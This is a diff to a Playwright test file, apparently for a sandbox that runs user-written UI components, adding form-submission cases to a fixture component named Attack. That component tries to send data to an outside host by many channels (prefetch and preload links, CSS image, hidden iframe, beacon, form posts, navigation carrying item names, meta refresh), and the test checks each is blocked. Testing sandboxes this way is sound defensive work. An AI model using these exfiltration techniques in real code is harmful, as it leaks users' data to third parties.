@@ -5,7 +5,7 @@ import type { AddressInfo } from 'node:net'
 import { expect, type Page } from '@playwright/test'
 
 const option = (id: string, name: string, color: number) => ({ id, name, color })
-const LIST = `import { useBoard, useSaved, Button, money } from 'pixboard'
+const LIST = `import { useBoard, useSaved, AddItem, Button, money } from 'pixboard'
 
 export default function Trip() {
   const { items, add, update } = useBoard()
@@ -22,6 +22,8 @@ export default function Trip() {
       </ul>
       <p id="taps">Taps: {taps}</p>
       <Button onClick={() => add('Fado night', { cost: { amount: 40, currency: 'EUR' } })}>Add plan</Button>
+      <form onSubmit={() => add('Surf lesson')}><button>Submit plan</button></form>
+      <AddItem label="Add an item" />
     </div>
   )
 }`
@@ -61,13 +63,13 @@ export default function Attack() {
       document.body.append(f); setTimeout(no, 1500)
     }))
     document.head.insertAdjacentHTML('beforeend', '<link rel="prefetch" href="' + OUT + '/prefetch"><link rel="preload" as="image" href="' + OUT + '/preload"><link rel="stylesheet" href="' + OUT + '/style">')
-    document.body.insertAdjacentHTML('beforeend', '<div style="width:9px;height:9px;background:url(' + OUT + '/css)"></div><iframe src="' + OUT + '/inner" hidden></iframe><form action="' + OUT + '/form" id="form"></form>')
-    try { (document.getElementById('form') as HTMLFormElement).submit() } catch {}
+    document.body.insertAdjacentHTML('beforeend', '<div style="width:9px;height:9px;background:url(' + OUT + '/css)"></div><iframe src="' + OUT + '/inner" hidden></iframe>')
     try { navigator.sendBeacon(OUT + '/beacon', 'x') } catch {}
   }, [])
   return (
     <>
       <button id="leave" onClick={() => { location.href = OUT + '/leave?items=' + items.map((i) => i.name).join() }}>Leave</button>
+      <form action={OUT + '/form'}><input name="items" defaultValue="x" /><button>Submit</button><button type="button" onClick={(e) => e.currentTarget.form!.submit()}>Send</button></form>
       <button id="refresh" onClick={() => document.head.insertAdjacentHTML('beforeend', '<meta http-equiv="refresh" content="0;url=' + OUT + '/refresh">')}>Refresh</button>
       <pre id="tried">{JSON.stringify(got)}</pre>
     </>
@@ -147,7 +149,7 @@ export async function attacksFail(page: Page, heard: () => { leaks: string[]; ud
   await expect(frame.locator('#tried')).toContainText('nested kit', { timeout: 30_000 })
   await expect.poll(async () => Object.keys(JSON.parse(await frame.locator('#tried').innerText()) as object).length).toBe(BLOCKED.length)
   expect(JSON.parse(await frame.locator('#tried').innerText())).toEqual(Object.fromEntries(BLOCKED.map((name) => [name, 'blocked'])))
-  for (const button of ['Leave', 'Refresh']) {
+  for (const button of ['Leave', 'Submit', 'Send', 'Refresh']) {
     await frame.getByRole('button', { name: button }).click()
     await page.waitForTimeout(1500)
     await page.reload()
